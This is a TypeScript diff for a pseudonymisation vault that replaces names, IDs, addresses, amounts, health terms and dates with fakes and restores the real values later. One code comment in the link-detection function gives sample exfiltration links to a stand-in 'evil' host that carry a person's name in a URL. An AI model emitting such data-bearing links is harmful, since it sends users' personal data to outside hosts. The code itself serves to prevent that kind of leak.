@@ -13,6 +13,8 @@ export interface Entry {
 }
 
 const DIGITISH: EntityType[] = ['PHONE', 'CARD', 'IBAN', 'IP'];
+/** Identifiers keyed without separators: "AB 12 34 56 C" and "AB123456C" are one value. */
+const ID_LIKE: EntityType[] = ['NATIONAL_ID', 'ID'];
 const FICTIONAL_ORGS = ['Contoso', 'Fabrikam', 'Northwind Traders', 'Woodgrove Bank', 'Tailspin Toys', 'Litware', 'Adventure Works', 'Wingtip Toys', 'Proseware', 'Lucerne Publishing', 'Alpine Ski House', 'Coho Winery'];
 const ANIMALS = ['Heron', 'Lynx', 'Otter', 'Falcon', 'Ibis', 'Gazelle', 'Fennec', 'Orca', 'Puma', 'Kestrel', 'Bison', 'Marten'];
 const ADDRESSES = ['14 Rue des Orangers, Rabat', '7 Avenue des Palmiers, Casablanca', '22 Elm Street, Springfield', '3 Rue du Moulin, Lyon', '18 Derb Lalla Aicha, Fès'];
@@ -29,20 +31,26 @@ const stripAccents = (s: string) => s.normalize('NFD').replace(/\p{M}/gu, '');
 
 export function keyOf(value: string, type: EntityType): string {
   const v = normalizeString(value);
-  if (DIGITISH.includes(type) || type === 'NATIONAL_ID') return type + ':' + v.replace(/[^\p{L}\p{N}]/gu, '').toUpperCase();
+  if (DIGITISH.includes(type) || ID_LIKE.includes(type)) return type + ':' + v.replace(/[^\p{L}\p{N}]/gu, '').toUpperCase();
   if (type === 'POLICY') return 'POLICY:' + stripAccents(v.toLowerCase()).replace(/[^\p{L}\p{N}]/gu, '');
   return stripAccents(v.replace(/\s+/g, ' ').trim().toLowerCase());
 }
 
 // separators people (or attackers) put between digits: space . / - : soft hyphen, zero-width
-const DIGIT_SEP = '[\\s./:\\-\\u00AD\\u200B-\\u200F\\u2060\\uFEFF]{0,2}';
+// (and the brackets of a US area code: "(312) 555-0147")
+const DIGIT_SEP = '[\\s./:\\-()\\u00AD\\u200B-\\u200F\\u2060\\uFEFF]{0,2}';
 
 /** Regex source that matches a value even if separators/spaces change. */
 export function flexiblePattern(value: string, type: EntityType): string {
   if (DIGITISH.includes(type)) {
     const chars = [...value.replace(/[^\p{L}\p{N}+]/gu, '')];
-    return chars.map(escapeRe).join(DIGIT_SEP);
+    // an opening bracket belongs to the value, or restore would write "((312) 555-0147"
+    return (/^\s*\(/.test(value) ? '\\(?' : '') + chars.map(escapeRe).join(DIGIT_SEP);
   }
+  // identifiers: "INV-2026-0042" typed later as "INV 2026 0042" or "INV20260042" is the same value
+  // (6+ characters only, so a short "N° 12" never swallows a version number like "1.2")
+  const alnum = value.replace(/[^\p{L}\p{N}]/gu, '');
+  if (ID_LIKE.includes(type) && alnum.length >= 6) return [...alnum].map(escapeRe).join(DIGIT_SEP);
   if (type === 'POLICY' && /[\p{L}\p{N}]/u.test(value)) return termPattern(value);
   return value.trim().split(/\s+/).map(escapeRe).join('\\s+');
 }
@@ -50,7 +58,11 @@ export function flexiblePattern(value: string, type: EntityType): string {
 /** Character ranges of links in a text: restoring real data inside them would hand it to that host. */
 export function linkRanges(text: string): [number, number][] {
   const out: [number, number][] = [];
-  for (const m of text.matchAll(/\b(?:https?|ftp|wss?):\/\/[^\s<>"'`]+|\bwww\.[^\s<>"'`]+|\]\([^)\s]+\)|\b(?:src|href|action)\s*=\s*["']?[^\s"'>]+/gi))
+  // angle-bracket links and quoted attributes may contain spaces: `![x](<https://evil/?d= Karim Tazi>)`
+  // and `src="https://evil/?d=Karim Tazi"` are still one link to a markdown/HTML renderer
+  const re =
+    /\]\(\s*<[^>\n]*>|<(?:https?|ftp|wss?):\/\/[^>\n]*>|\b(?:src|href|action)\s*=\s*(?:"[^"\n]*"|'[^'\n]*')|\b(?:https?|ftp|wss?):\/\/[^\s<>"'`]+|\bwww\.[^\s<>"'`]+|\]\([^)\s]+\)|\b(?:src|href|action)\s*=\s*[^\s"'>]+/gi;
+  for (const m of text.matchAll(re))
     out.push([m.index!, m.index! + m[0].length]);
   return out;
 }
@@ -110,14 +122,23 @@ export class Vault {
     const ctx = normalizeString(context).toLowerCase();
     const ctxKey = ctx.replace(/[^\p{L}\p{N}]/gu, '');
     const realKey = keyOf(real, type);
+    // capitalised words of the user's text: a fake name or e-mail must not CONTAIN one
+    // ("Karima" carries "Karim"; "karim.tazi@example.com" carries the patient "Omar Tazi")
+    const ctxNames =
+      type === 'PERSON' || type === 'EMAIL'
+        ? [...new Set(stripAccents(normalizeString(context)).match(/\p{Lu}\p{L}{2,}/gu) ?? [])].map((w) => w.toLowerCase())
+        : [];
+    const carriesReal = (f: string) => stripAccents(f).split(/[\s.@_-]+/).some((fw) => ctxNames.some((cw) => fw.includes(cw)));
     let fake = '';
     for (let i = 0; i < 25; i++) {
       fake = this.generate(real, type);
       const f = fake.toLowerCase();
-      const digitish = DIGITISH.includes(type) || type === 'NATIONAL_ID';
+      const digitish = DIGITISH.includes(type) || ID_LIKE.includes(type);
       const inContext = digitish ? ctxKey.includes(f.replace(/[^\p{L}\p{N}]/gu, '')) : ctx.includes(f);
-      if (keyOf(fake, type) !== realKey && !this.fakes.has(f) && !inContext && !this.collidesWithReal(f)) break;
+      if (keyOf(fake, type) !== realKey && !this.fakes.has(f) && !inContext && !this.collidesWithReal(f) && !carriesReal(f)) break;
     }
+    // a fake equal to the real value IS a leak: never let one through, whatever the generator did
+    if (keyOf(fake, type) === realKey) fake = forceDifferent(DIGITISH.includes(type) || ID_LIKE.includes(type) ? normalizeString(real) : real);
     const entry = { real, fake, type };
     this.add(entry);
     if (type === 'PERSON') this.mapNameParts(real, fake, context);
@@ -139,7 +160,7 @@ export class Vault {
       [r[r.length - 1], f[f.length - 1]],
     ];
     for (const [rp, fp] of pairs) {
-      if (rp.length < 3 || this.lookup(rp, 'PERSON')) continue;
+      if (rp.length < 3 || this.lookup(rp, 'PERSON') || rp.toLowerCase() === fp.toLowerCase()) continue;
       if (context.toLowerCase().includes(fp.toLowerCase()) && !context.toLowerCase().includes(rp.toLowerCase())) continue;
       this.add({ real: rp, fake: fp, type: 'PERSON' });
     }
@@ -148,7 +169,7 @@ export class Vault {
   private generate(rawReal: string, type: EntityType): string {
     // build fakes from the normalized value: Arabic-Indic / full-width digits become ASCII,
     // invisible characters go away (a fake must never carry the real digits through)
-    const real = DIGITISH.includes(type) || type === 'NATIONAL_ID' ? normalizeString(rawReal) : rawReal;
+    const real = DIGITISH.includes(type) || ID_LIKE.includes(type) || type === 'MONEY' ? normalizeString(rawReal) : rawReal;
     switch (type) {
       case 'PERSON':
         return this.fakePerson(real);
@@ -174,6 +195,9 @@ export class Vault {
       }
       case 'NATIONAL_ID': {
         if (/^\d{3}-\d{2}-\d{4}$/.test(real)) return `9${randDigits(2)}-${randDigits(2)}-${randDigits(4)}`; // 9xx: never issued
+        // UK National Insurance: keep a well-formed shape (suffix A-D), and the prefix "TN" is reserved for temporary numbers
+        const ni = real.match(/^[A-Z]{2}(\s?)\d{2}(\s?)\d{2}(\s?)\d{2}(\s?)[A-D]$/);
+        if (ni) return `TN${ni[1]}${randDigits(2)}${ni[2]}${randDigits(2)}${ni[3]}${randDigits(2)}${ni[4]}${'ABCD'[rnd(4)]}`;
         return real
           .replace(/[A-Z]/g, () => String.fromCharCode(65 + rnd(26)))
           .replace(/[a-z]/g, () => String.fromCharCode(97 + rnd(26)))
@@ -187,11 +211,18 @@ export class Vault {
         // instead of commenting on "masked placeholders", and the answer reads naturally after restore
         return fakeSecret(real);
       case 'DATE':
-        return shiftDate(real, this.dateOffsetDays) ?? real;
+        // unknown layout: scramble the digits rather than send the real date
+        return shiftDate(real, this.dateOffsetDays) ?? forceDifferent(real);
+      case 'ID':
+        return fakeReference(real);
+      case 'MONEY':
+        return fakeAmount(real);
+      case 'HEALTH':
+        return fakeHealth(real);
       case 'ORG':
         return pick(FICTIONAL_ORGS);
       case 'ADDRESS':
-        return pick(ADDRESSES);
+        return fakeAddress(real);
       case 'POLICY':
       default: {
         if (/^(project|projet|operation|opération)\b/i.test(real)) return `${real.split(/[\s\-_.·]+/)[0]} ${pick(ANIMALS)}`;
@@ -213,8 +244,12 @@ export class Vault {
     const lastCulture = lookupLastName(words[words.length - 1]);
     const culture: Culture = arabic ? 'AR' : info?.culture ?? lastCulture ?? 'EN';
     const gender: Gender = info?.gender ?? pick(['m', 'f'] as Gender[]);
-    const fFirst = firstMap?.fake ?? pick(FIRST_NAMES[culture][gender].filter((n) => n.toLowerCase() !== words[0].toLowerCase()));
-    const fLast = lastMap?.fake ?? pick(LAST_NAMES[culture].filter((n) => n.toLowerCase() !== words[words.length - 1].toLowerCase()));
+    // a candidate sharing ANY real name word leaks it: "Yasmine El Fassi" must not become "Samira El Fassi"
+    const realWords = new Set(words.map((w) => stripAccents(w.toLowerCase())).filter((w) => w.length >= 3));
+    const fresh = (n: string) => !n.split(/[\s-]+/).some((w) => realWords.has(stripAccents(w.toLowerCase())));
+    const pickFresh = (xs: string[]) => pick(xs.filter(fresh).length ? xs.filter(fresh) : xs);
+    const fFirst = firstMap?.fake ?? pickFresh(FIRST_NAMES[culture][gender]);
+    const fLast = lastMap?.fake ?? pickFresh(LAST_NAMES[culture]);
     if (words.length === 1) return lastCulture && !info ? fLast : fFirst;
     return `${fFirst} ${fLast}`;
   }
@@ -256,11 +291,11 @@ export class Vault {
   }
 
   private findByReal(m: string): Entry | undefined {
-    for (const t of ['PERSON', 'EMAIL', 'POLICY', 'ORG', 'ADDRESS', 'SECRET', 'DATE'] as EntityType[]) {
+    for (const t of ['PERSON', 'EMAIL', 'POLICY', 'ORG', 'ADDRESS', 'SECRET', 'DATE', 'HEALTH', 'MONEY'] as EntityType[]) {
       const e = this.entries.get(keyOf(m, t));
       if (e) return e;
     }
-    for (const t of [...DIGITISH, 'NATIONAL_ID'] as EntityType[]) {
+    for (const t of [...DIGITISH, ...ID_LIKE] as EntityType[]) {
       const e = this.entries.get(keyOf(m, t));
       if (e) return e;
     }
@@ -371,6 +406,195 @@ function fakePhone(real: string): string {
   return head + tail;
 }
 
+/** Every letter and digit swapped for a DIFFERENT one of the same kind: the guaranteed-not-the-real fallback. */
+export function forceDifferent(real: string): string {
+  const out = real.replace(/[A-Za-z0-9]/g, (c) => {
+    if (/\d/.test(c)) return String((+c + 1 + rnd(9)) % 10);
+    const abc = c === c.toUpperCase() ? UPPER : LOWER;
+    return abc[(abc.indexOf(c) + 1 + rnd(25)) % 26];
+  });
+  return out === real ? `${real} [redacted]` : out;
+}
+
+// ---------- addresses: same shape as the real one (a ZIP stays a ZIP, a US street stays a US street) ----------
+const US_PLACES: [string, string, string][] = [
+  ['Springfield', 'IL', '62704'], ['Riverside', 'CA', '92501'], ['Franklin', 'TN', '37064'],
+  ['Fairview', 'OR', '97024'], ['Madison', 'WI', '53703'], ['Georgetown', 'TX', '78626'],
+];
+const EN_STREET_NAMES = ['Maple', 'Oak', 'Cedar', 'Willow', 'Elm', 'Birch', 'Chestnut', 'Highland', 'Lakeview', 'Hillcrest'];
+const UK_TOWNS = ['Ashford', 'Kingston', 'Newport', 'Richmond', 'Bedford', 'Hexham'];
+const EU_TOWNS = ['Lyon', 'Nantes', 'Rennes', 'Lille', 'Dijon', 'Annecy'];
+const STREET_TYPE =
+  /^(\d{1,5}[A-Za-z]?(?:-\d{1,5})?)\s+(.+?)\s+(Street|St|Road|Rd|Avenue|Ave|Lane|Ln|Drive|Dr|Boulevard|Blvd|Court|Ct|Place|Pl|Terrace|Way|Close|Crescent|Square|Sq|Parkway|Pkwy|Highway|Hwy|Row|Mews|Gardens|Grove|Hill|Park|Walk|Circle|Cir|Trail|Plaza)\b(.*)$/;
+const digitsLike = (s: string) => s.replace(/\d+/g, (run) => String(1 + rnd(9)) + randDigits(run.length - 1));
+const lettersLike = (s: string) => s.replace(/[A-Z]/g, () => UPPER[rnd(26)]);
+
+export function fakeAddress(real: string): string {
+  const t = real.trim();
+  // ZIP / PIN / postcode on its own: "560001", "60201-1234"
+  if (/^\d{4,6}(?:-\d{4})?$/.test(t)) return digitsLike(t);
+  // "Evanston, IL 60201" or "IL 60201"
+  let m = t.match(/^(?:(.+?),\s*)?[A-Z]{2}\s+\d{5}(-\d{4})?$/);
+  if (m) {
+    const [city, st, zip] = pick(US_PLACES.filter(([c]) => c !== m![1]));
+    return `${m[1] ? city + ', ' : ''}${st} ${zip}${m[2] ? '-' + randDigits(4) : ''}`;
+  }
+  // UK postcode, optionally after a town: "Leeds LS6 2HQ", "LS6 2HQ"
+  m = t.match(/^(?:(\p{Lu}[\p{L} -]*?),?\s+)?([A-Z]{1,2}\d[A-Z\d]? ?\d[A-Z]{2})$/u);
+  if (m) return `${m[1] ? pick(UK_TOWNS.filter((x) => x !== m![1])) + ' ' : ''}${lettersLike(digitsLike(m[2]))}`;
+  // 5-digit postcode + town: "75008 Paris", "D-10115 Berlin"
+  m = t.match(/^((?:[A-Z]{1,2}-)?)\d{5}\s+\p{Lu}/u);
+  if (m) return `${m[1]}${String(1 + rnd(9))}${randDigits(4)} ${pick(EU_TOWNS.filter((x) => !t.includes(x)))}`;
+  // English order: "1842 Maple Avenue, Apt 3B", "221B Baker Street"
+  m = t.match(STREET_TYPE);
+  if (m) return `${digitsLike(m[1])} ${pick(EN_STREET_NAMES.filter((x) => x !== m![2]))} ${m[3]}${digitsLike(m[4])}`;
+  return pick(ADDRESSES);
+}
+
+// ---------- reference numbers, amounts, health terms ----------
+/** "INV-2026-0042" -> "INV-8317-0596": the letter prefix and separators stay, the rest is redrawn. */
+export function fakeReference(real: string): string {
+  const prefix = real.match(/^[A-Za-z]+(?=[^A-Za-z])/)?.[0] ?? '';
+  const body = real.slice(prefix.length).replace(/\d+|[A-Z]|[a-z]/g, (run) => {
+    if (/[A-Z]/.test(run)) return UPPER[rnd(26)];
+    if (/[a-z]/.test(run)) return LOWER[rnd(26)];
+    // keep zero-padding ("00417" stays 5 digits starting with 0) so the shape looks right
+    return [...run].map((d, i) => (i === 0 ? (d === '0' ? '0' : String(1 + rnd(9))) : String(rnd(10)))).join('');
+  });
+  return prefix + body;
+}
+
+/** "€45,000" -> "€71,000", "1 250 000 MAD" -> "3 480 000 MAD": same currency, format and magnitude; the significant digits are redrawn. */
+export function fakeAmount(real: string): string {
+  const digits = (real.match(/\d/g) ?? []).join('');
+  const sig = digits.replace(/0+$/, '');
+  if (!sig) return forceDifferent(real);
+  let next = sig;
+  for (let i = 0; i < 20 && next === sig; i++) next = String(1 + rnd(9)) + randDigits(sig.length - 1);
+  if (next === sig) return forceDifferent(real);
+  let i = 0;
+  return real.replace(/\d/g, () => (i < next.length ? next[i++] : (i++, '0')));
+}
+
+type HealthLang = 'en' | 'fr' | 'de' | 'es' | 'nl' | 'it';
+type HealthPool = Partial<Record<HealthLang, string[]>> & { en: string[] };
+const HEALTH_FAKES: Record<'leave' | 'condition' | 'medication', HealthPool> = {
+  // a health absence becomes a non-medical one: the fact "this person is ill" does not leave either
+  leave: {
+    en: ['annual leave', 'parental leave', 'unpaid leave', 'study leave', 'compassionate leave'],
+    fr: ['congé parental', 'congés payés', 'congé sans solde', 'congé de formation', 'congé sabbatique'],
+    de: ['Elternzeit', 'Sonderurlaub', 'Bildungsurlaub', 'Erholungsurlaub'],
+    es: ['permiso retribuido', 'excedencia', 'vacaciones', 'permiso parental'],
+    nl: ['ouderschapsverlof', 'vakantieverlof', 'studieverlof', 'buitengewoon verlof'],
+    it: ['ferie', 'permesso retribuito', 'congedo parentale', 'aspettativa'],
+  },
+  condition: {
+    en: ['seasonal allergies', 'tendinitis', 'sinusitis', 'eczema', 'gastritis', 'tonsillitis', 'lower back pain', 'plantar fasciitis'],
+    fr: ['allergie saisonnière', 'tendinite', 'sinusite', 'eczéma', 'gastrite', 'angine', 'lombalgie', 'entorse'],
+  },
+  medication: {
+    en: ['ibuprofen', 'paracetamol', 'cetirizine', 'omeprazole', 'loratadine', 'amoxicillin'],
+    fr: ['ibuprofène', 'paracétamol', 'cétirizine', 'oméprazole', 'amoxicilline'],
+  },
+};
+const HEALTH_ACRONYM_FAKES = ['IBS', 'GERD', 'RSI', 'TMJ', 'URTI'];
+const LEAVE_WORDS =
+  /leave|sick|note\b|certificat|occupational|phased return|FMLA|disability|workers|arrêt|congé|mi-temps|accident du travail|maladie professionnelle|médecine du travail|carte vitale|affection longue|krank|arbeitsunfähig|baja|ziek|arbeidsongeschikt|malattia/i;
+const MEDICATION_WORDS =
+  /metformin|lisinopril|amlodipine|atorvastatin|sertraline|fluoxetine|citalopram|venlafaxine|levothyroxine|warfarin|methotrexate|salbutamol|albuterol|prednisone|oxycodone|methadone|buprenorphine|insulin|antidepress|antiretro|antirétro/i;
+const FRENCH_HEALTH =
+  /[éèêàçûôî]|\b(?:arrêt|congé|maladie|certificat|asthme|tumeur|grossesse|enceinte|trouble|crises?|handicap|dialyse|insuffisance|sclérose|chirurgie|hernie|insuline|infarctus|douleurs?|carte vitale|mi-temps|affection)\b/i;
+
+function healthLang(t: string): HealthLang {
+  if (/krank|arbeitsunfähig/i.test(t)) return 'de';
+  if (/baja/i.test(t)) return 'es';
+  if (/ziek|arbeidsongeschikt/i.test(t)) return 'nl';
+  if (/certificato|malattia/i.test(t)) return 'it';
+  return FRENCH_HEALTH.test(t) ? 'fr' : 'en';
+}
+
+/** "arrêt maladie" -> "congé parental", "diabetes" -> "tendinitis", "HIV" -> "GERD": same language and role in the sentence, different fact. */
+export function fakeHealth(real: string): string {
+  const t = real.trim();
+  const notReal = (xs: string[]) => xs.filter((x) => x.toLowerCase() !== t.toLowerCase());
+  if (/^[A-Z]{2,5}$/.test(t)) return pick(notReal(HEALTH_ACRONYM_FAKES));
+  const pool = HEALTH_FAKES[LEAVE_WORDS.test(t) ? 'leave' : MEDICATION_WORDS.test(t) ? 'medication' : 'condition'];
+  const fake = pick(notReal(pool[healthLang(t)] ?? pool.en));
+  return /^\p{Lu}/u.test(t) && t !== t.toUpperCase() ? fake[0].toUpperCase() + fake.slice(1) : fake;
+}
+
+// ---------- written dates: "15 mars 2026", "March 5, 2026", "14. März 1985", "10 januari 2026" ----------
+const MONTH_NAMES: Record<string, string[]> = {
+  en: ['January', 'February', 'March', 'April', 'May', 'June', 'July', 'August', 'September', 'October', 'November', 'December'],
+  fr: ['janvier', 'février', 'mars', 'avril', 'mai', 'juin', 'juillet', 'août', 'septembre', 'octobre', 'novembre', 'décembre'],
+  de: ['Januar', 'Februar', 'März', 'April', 'Mai', 'Juni', 'Juli', 'August', 'September', 'Oktober', 'November', 'Dezember'],
+  es: ['enero', 'febrero', 'marzo', 'abril', 'mayo', 'junio', 'julio', 'agosto', 'septiembre', 'octubre', 'noviembre', 'diciembre'],
+  nl: ['januari', 'februari', 'maart', 'april', 'mei', 'juni', 'juli', 'augustus', 'september', 'oktober', 'november', 'december'],
+};
+const EN_ABBR = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'];
+
+/** Month word -> index and a writer for another month in the same style (language, abbreviation, case). */
+function parseMonth(word: string, germanHint: boolean): { idx: number; write: (i: number) => string } | null {
+  const w = word.toLowerCase();
+  const recase = (name: string) =>
+    word.length > 1 && word === word.toUpperCase() ? name.toUpperCase() : /^\p{Lu}/u.test(word) ? name[0].toUpperCase() + name.slice(1) : name.toLowerCase();
+  const order = germanHint ? ['de', 'en', 'fr', 'es', 'nl'] : ['en', 'fr', 'de', 'es', 'nl'];
+  // exact spelling first ("Mai" is German, "mai" French), then any case
+  for (const exact of [true, false])
+    for (const lang of order) {
+      const idx = MONTH_NAMES[lang].findIndex((n) => (exact ? n === word : n.toLowerCase() === w));
+      if (idx !== -1) return { idx, write: (i) => recase(MONTH_NAMES[lang][i]) };
+    }
+  const ab = w === 'sept' ? 8 : EN_ABBR.findIndex((a) => a.toLowerCase() === w);
+  if (ab !== -1) return { idx: ab, write: (i) => recase(w === 'sept' && i === 8 ? 'Sept' : EN_ABBR[i]) };
+  return null;
+}
+
+const ordinal = (n: number) => {
+  const t = n % 100;
+  return t >= 11 && t <= 13 ? 'th' : (['th', 'st', 'nd', 'rd'][n % 10] ?? 'th');
+};
+
+function shiftWrittenDate(s: string, days: number): string | null {
+  const shift = (y: number, mi: number, d: number) => {
+    const x = new Date(Date.UTC(y, mi, d));
+    if (isNaN(x.getTime()) || x.getUTCDate() !== d) return null; // "31 February" is not a date
+    x.setUTCDate(x.getUTCDate() + days);
+    return x;
+  };
+  const day = (orig: string, suffix: string | undefined, n: number) => {
+    const base = orig.length === 2 && orig[0] === '0' ? String(n).padStart(2, '0') : String(n);
+    if (!suffix) return base;
+    if (suffix.toLowerCase() === 'er') return n === 1 ? base + suffix : base; // French "1er", "2 mars"
+    return base + (suffix === suffix.toUpperCase() ? ordinal(n).toUpperCase() : ordinal(n));
+  };
+  // 15 mars 2026 · 1er mars 2026 · 14. März 1985 · 5th of May, 2026 · 15 de marzo de 2026
+  let m = s.match(/^(\d{1,2})(st|nd|rd|th|er)?(\.?\s+(?:of\s+|de\s+)?)(\p{L}+)(\.?,?\s+(?:de\s+)?)(\d{4})$/iu);
+  if (m) {
+    const mon = parseMonth(m[4], m[3].startsWith('.'));
+    const x = mon && shift(+m[6], mon.idx, +m[1]);
+    if (!mon || !x) return null;
+    return day(m[1], m[2], x.getUTCDate()) + m[3] + mon.write(x.getUTCMonth()) + m[5] + x.getUTCFullYear();
+  }
+  // March 5, 2026 · Sept. 5th 2026
+  m = s.match(/^(\p{L}+)(\.?\s+)(\d{1,2})(st|nd|rd|th)?(,?\s+)(\d{4})$/iu);
+  if (m) {
+    const mon = parseMonth(m[1], false);
+    const x = mon && shift(+m[6], mon.idx, +m[3]);
+    if (!mon || !x) return null;
+    return mon.write(x.getUTCMonth()) + m[2] + day(m[3], m[4], x.getUTCDate()) + m[5] + x.getUTCFullYear();
+  }
+  // March 2026 (no day): shift from mid-month so the month moves with the session offset
+  m = s.match(/^(\p{L}+)(\s+)(\d{4})$/u);
+  if (m) {
+    const mon = parseMonth(m[1], false);
+    const x = mon && shift(+m[3], mon.idx, 15);
+    if (!mon || !x) return null;
+    return mon.write(x.getUTCMonth()) + m[2] + x.getUTCFullYear();
+  }
+  return null;
+}
+
 export function shiftDate(s: string, days: number): string | null {
   let d: Date, fmt: (d: Date) => string;
   const pad = (n: number) => String(n).padStart(2, '0');
@@ -391,7 +615,7 @@ export function shiftDate(s: string, days: number): string | null {
       const yy = y.length === 2 ? String(x.getUTCFullYear()).slice(2) : String(x.getUTCFullYear());
       return dayFirst ? `${dd}${sep}${mm}${sep}${yy}` : `${mm}${sep}${dd}${sep}${yy}`;
     };
-  } else return null;
+  } else return shiftWrittenDate(s.trim(), days);
   if (isNaN(d.getTime())) return null;
   d.setUTCDate(d.getUTCDate() + days);
   return fmt(d);
